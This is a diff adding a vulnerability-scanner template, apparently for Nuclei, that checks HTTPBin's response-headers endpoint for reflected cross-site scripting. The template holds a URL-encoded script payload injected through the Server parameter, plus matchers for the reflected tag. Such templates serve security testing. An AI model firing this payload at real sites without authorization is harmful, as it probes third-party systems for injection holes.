@@ -1,0 +1,29 @@
+id: httpbin-contenttype-xss
+info:
+  name: HTTPBin - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - httpbin
+  - oss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/response-headers?Content-Type=text/html&Server=%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"Server":'
+    - '"<script>alert(document.domain)</script>"'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
